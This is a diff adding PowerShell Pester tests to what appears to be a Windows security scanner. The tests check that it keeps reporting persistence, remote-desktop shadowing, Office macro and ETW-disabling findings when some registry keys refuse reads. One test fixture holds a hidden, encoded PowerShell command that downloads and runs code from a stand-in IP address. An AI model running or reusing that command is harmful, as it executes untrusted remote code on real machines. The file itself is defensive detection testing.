@@ -757,3 +757,139 @@ Describe 'The registry walk hands the payload test only what can hold a payload 
         finally { $k.Close(); [Microsoft.Win32.Registry]::CurrentUser.DeleteSubKeyTree($sub, $false) }
     }
 }
+
+Describe 'A key that denies reading costs its own checks, and not the rest of a part (1.32.0)' {
+    # Any program can deny reading a key of its own user, for that user and so for a scan the same user starts elevated.
+    BeforeAll {
+        $script:WasAdminToo = $script:Pl.IsAdmin
+        function script:Deny-TestKey { throw (New-Object System.Security.SecurityException('Requested registry access is not allowed.')) }
+        function script:Get-TestUnread { @($script:Pl.RegUnread | ForEach-Object { [string]$_.Path }) }
+        function script:Set-TestNoReads {
+            Mock Get-PlServiceTable { @{} }
+            Mock Get-PlProfileDirs { @() }
+            Mock Test-PlOnDisk { $false }
+            Mock Get-PlRegValue { $null }
+            Mock Get-PlRegValues { @() }
+            Mock Get-PlRegSubKeyNames { @() }
+            Mock Get-PlRegState { [pscustomobject]@{ Exists = $false; KeyExists = $false; Type = $null; Data = $null } }
+        }
+    }
+    BeforeEach {
+        Initialize-PlState
+        $script:Pl.IsAdmin = $true
+        Mock Write-PlLog { return }
+    }
+    AfterAll { Initialize-PlState; $script:Pl.IsAdmin = $script:WasAdminToo }
+    It 'answers as Get-PlRegState does, and a refusal as a value that is not set, with a note' {
+        Mock Get-PlRegState { [pscustomobject]@{ Exists = $true; KeyExists = $true; Type = 'DWord'; Data = 4 } }
+        Mock Get-PlRegState { Deny-TestKey } -ParameterFilter { $Path -eq 'HKCU\Closed' }
+        $s = Read-PlRegState -Path 'HKCU\Open' -Name 'V'
+        '{0} {1} {2}' -f $s.Exists, $s.Type, $s.Data | Should -BeExactly 'True DWord 4'
+        Should -Invoke Get-PlRegState -Times 1 -Exactly -ParameterFilter { $Path -eq 'HKCU\Open' -and $Name -eq 'V' }
+        $script:Pl.RegUnreadCount | Should -Be 0
+        $script:Pl.ReadFor = @('PERS-OFFICE')
+        $s = Read-PlRegState -Path 'HKCU\Closed' -Name 'V'
+        $s.Exists | Should -BeFalse
+        $s.Data | Should -BeNullOrEmpty
+        $script:Pl.RegUnread.Count | Should -Be 1
+        @($script:Pl.RegUnread[0].For) | Should -Be @('PERS-OFFICE')
+        $script:Pl.RegUnread[0].Text | Should -BeExactly 'HKCU\Closed: Requested registry access is not allowed.'
+    }
+    It 'still finds what is behind a refused key of <Part>' -TestCases @(
+        @{ Part = 'Get-PlHideRemote'; Closed = 'HKLM\SYSTEM\CurrentControlSet\Services\TermService\Parameters'; Open = 'HKCU\SOFTWARE\Policies\Microsoft\Windows NT\Terminal Services'; Value = 'Shadow'; Data = 4; Want = 'Remote Desktop shadowing without consent (4, user policy)' }
+        @{ Part = 'Get-PlHideRemote'; Closed = 'HKCU\SOFTWARE\Policies\Microsoft\Windows NT\Terminal Services'; Open = 'HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp'; Value = 'Shadow'; Data = 2; Want = 'Remote Desktop shadowing without consent (2)' }
+        @{ Part = 'Get-PlHideOffice'; Closed = 'HKCU\Software\Microsoft\Office\16.0\Word\Security'; Open = 'HKCU\Software\Microsoft\Office\16.0\Excel\Security'; Value = 'VBAWarnings'; Data = 1; Want = 'Excel VBAWarnings = 1' }
+    ) {
+        param($Part, $Closed, $Open, $Value, $Data, $Want)
+        Set-TestNoReads
+        $script:TestClosed = $Closed; $script:TestOpen = $Open; $script:TestValue = $Value; $script:TestData = $Data
+        Mock Get-PlRegState { Deny-TestKey } -ParameterFilter { $Path -eq $script:TestClosed }
+        Mock Get-PlRegState { [pscustomobject]@{ Exists = $true; KeyExists = $true; Type = 'String'; Data = $script:TestData } } -ParameterFilter { $Path -eq $script:TestOpen -and $Name -eq $script:TestValue }
+        $items = @(& $Part)
+        @($items | ForEach-Object { [string]$_.Name }) | Should -Be @($Want)
+        @(Get-TestUnread | Select-Object -Unique) | Should -Be @($Closed)
+    }
+    It 'still finds the event tracing switched off behind a refused key: <Closed>' -Tag 'Windows' -Skip:(-not $script:OnWindows) -TestCases @(
+        @{ Closed = 'HKLM\SOFTWARE\Microsoft\.NETFramework'; Open = 'HKCU\Environment'; Value = 'DOTNET_ETWEnabled'; Data = '0'; Want = 'DOTNET_ETWEnabled = 0' }
+        @{ Closed = 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment'; Open = 'HKCU\Environment'; Value = 'COMPlus_ETWEnabled'; Data = '0'; Want = 'COMPlus_ETWEnabled = 0' }
+    ) {
+        param($Closed, $Open, $Value, $Data, $Want)
+        Set-TestNoReads
+        $script:TestClosed = $Closed; $script:TestOpen = $Open; $script:TestValue = $Value; $script:TestData = $Data
+        Mock Get-PlRegState { Deny-TestKey } -ParameterFilter { $Path -eq $script:TestClosed }
+        Mock Get-PlRegState { [pscustomobject]@{ Exists = $true; KeyExists = $true; Type = 'String'; Data = $script:TestData } } -ParameterFilter { $Path -eq $script:TestOpen -and $Name -eq $script:TestValue }
+        $items = @(Get-PlHideEvasion)
+        @($items | ForEach-Object { [string]$_.Name }) | Should -Be @($Want)
+        @(Get-TestUnread | Select-Object -Unique) | Should -Be @($Closed)
+    }
+    It 'reads on to the file replacements past a refused Safe Mode key' -Tag 'Windows' -Skip:(-not $script:OnWindows) {
+        Set-TestNoReads
+        Mock Get-PlRegState { Deny-TestKey } -ParameterFilter { $Path -like '*\Control\SafeBoot' }
+        Mock Get-PlRegValue { [string[]]@('\??\C:\Users\Public\x.dll', ('!\??\' + $env:SystemRoot + '\System32\version.dll')) } -ParameterFilter { $Name -eq 'PendingFileRenameOperations' }
+        $items = @(Get-PlHideEarlyBoot)
+        @($items | ForEach-Object { [string]$_.Name }) | Should -Be @('Replace at restart: version.dll')
+        Get-TestUnread | Should -Be @('HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot')
+    }
+    It 'walks the other two roots of the registry when one of them refuses, elevated or not (elevated: <Admin>)' -TestCases @(@{ Admin = $true }, @{ Admin = $false }) {
+        param($Admin)
+        $script:Pl.IsAdmin = $Admin
+        $script:TestLoad = 'powershell -nop -w hidden -enc ' + ('A' * 300) + '; IEX (New-Object Net.WebClient).DownloadString(''http://203.0.113.9/a'')'
+        $script:TestKey = [pscustomobject]@{}
+        $script:TestKey | Add-Member -MemberType ScriptMethod -Name GetValueNames -Value { , @('Load') }
+        $script:TestKey | Add-Member -MemberType ScriptMethod -Name GetSubKeyNames -Value { , @() }
+        $script:TestKey | Add-Member -MemberType ScriptMethod -Name GetValueKind -Value { [Microsoft.Win32.RegistryValueKind]::String }
+        $script:TestKey | Add-Member -MemberType ScriptMethod -Name GetValue -Value { $script:TestLoad }
+        Mock Open-PlRegKey { @{ Base = $null; Key = $script:TestKey; Own = $false } }
+        Mock Open-PlRegKey { Deny-TestKey } -ParameterFilter { $Path -eq 'HKCU\Software' }
+        $items = @(Get-PlHideRegistry)
+        @($items | ForEach-Object { [string]$_.Location }) | Should -Be @('HKLM\SOFTWARE [Load]', 'HKLM\SYSTEM\CurrentControlSet\Services [Load]')
+        Get-TestUnread | Should -Be @('HKCU\Software')
+        if ($null -ne $script:Pl.InvNotes) { $script:Pl.InvNotes.ContainsKey('PERS-REGHIDE') | Should -BeFalse -Because 'Windows ships no root administrators may not open' }
+    }
+    It 'reads the whole Persistence part past the per-user Winlogon key and the AppInit key, and leaves only their checks unanswered' -Tag 'Windows' -Skip:(-not $script:OnWindows) {
+        Mock Get-PlRegState { Deny-TestKey } -ParameterFilter { $Path -eq 'HKCU\Software\Microsoft\Windows NT\CurrentVersion\Winlogon' -or $Path -eq 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows' }
+        Mock Get-PlRegSubKeyNames { @('notepad.exe') } -ParameterFilter { $Path -like '*\Image File Execution Options' }
+        Mock Get-PlRegState { [pscustomobject]@{ Exists = $true; KeyExists = $true; Type = 'String'; Data = 'C:\Users\Public\x.exe' } } -ParameterFilter { $Path -like '*\notepad.exe' -and $Name -eq 'Debugger' }
+        Mock Get-PlRegSubKeyNames { Add-PlRegUnread -Path $Path -ErrorRecord $null; @() } -ParameterFilter { $Path -eq 'HKCU\Software\Classes\CLSID' }
+        Mock Get-PlRegValue { 'autocheck autochk *'; 'C:\Users\Public\boot.exe' } -ParameterFilter { $Name -eq 'BootExecute' }
+        $items = @(Get-PlInventory -Only @('Persistence'))
+        $names = @($items | ForEach-Object { [string]$_.Name })
+        $names | Should -Contain 'IFEO debugger for notepad.exe'
+        $names | Should -Contain 'BootExecute: C:\Users\Public\boot.exe'
+        $for = @{}
+        foreach ($u in $script:Pl.RegUnread) { $for[[string]$u.Path] = (@($u.For) -join ',') }
+        $for['HKCU\Software\Microsoft\Windows NT\CurrentVersion\Winlogon'] | Should -BeExactly 'PERS-WINLOGON,RA-RMM'
+        $for['HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows'] | Should -BeExactly 'PERS-APPINIT,RA-RMM'
+        $for['HKCU\Software\Classes\CLSID'] | Should -BeExactly 'PERS-COM,RA-RMM'
+        foreach ($id in @('PERS-WINLOGON', 'PERS-APPINIT', 'PERS-COM')) { (Test-PlInventoryFinding -Check (Get-PlCheckById $id) -Inventory @()).Status | Should -Be 'Error' -Because $id }
+        foreach ($id in @('PERS-LSA', 'PERS-NETSH', 'PERS-TIMEPROV')) { $script:Pl.InvErrors.ContainsKey($id) | Should -BeFalse -Because $id }
+    }
+    It 'reads past a key whose own user is denied reading it' -Tag 'Windows' -Skip:(-not $script:OnWindows) {
+        $sub = 'Software\PalisadeTest-' + [guid]::NewGuid().ToString('N')
+        $hkcu = [Microsoft.Win32.Registry]::CurrentUser
+        $k = $hkcu.CreateSubKey($sub)
+        $k.SetValue('V', 1, [Microsoft.Win32.RegistryValueKind]::DWord)
+        $k.Close()
+        $rule = New-Object System.Security.AccessControl.RegistryAccessRule([System.Security.Principal.WindowsIdentity]::GetCurrent().User, [System.Security.AccessControl.RegistryRights]::QueryValues, [System.Security.AccessControl.AccessControlType]::Deny)
+        $k = $hkcu.OpenSubKey($sub, [Microsoft.Win32.RegistryKeyPermissionCheck]::ReadWriteSubTree, [System.Security.AccessControl.RegistryRights]'ChangePermissions, ReadPermissions')
+        try {
+            $acl = $k.GetAccessControl([System.Security.AccessControl.AccessControlSections]::Access)
+            $acl.AddAccessRule($rule)
+            $k.SetAccessControl($acl)
+            { Get-PlRegState -Path ('HKCU\' + $sub) -Name 'V' } | Should -Throw
+            (Read-PlRegState -Path ('HKCU\' + $sub) -Name 'V').Exists | Should -BeFalse
+            Get-TestUnread | Should -Be @('HKCU\' + $sub)
+            [void]$acl.RemoveAccessRule($rule)
+            $k.SetAccessControl($acl)
+            (Read-PlRegState -Path ('HKCU\' + $sub) -Name 'V').Data | Should -Be 1
+        }
+        finally {
+            $acl = $k.GetAccessControl([System.Security.AccessControl.AccessControlSections]::Access)
+            [void]$acl.RemoveAccessRule($rule)
+            $k.SetAccessControl($acl)
+            $k.Close()
+            $hkcu.DeleteSubKeyTree($sub, $false)
+        }
+        $hkcu.OpenSubKey($sub) | Should -BeNullOrEmpty -Because 'the test leaves nothing behind'
+    }
+}
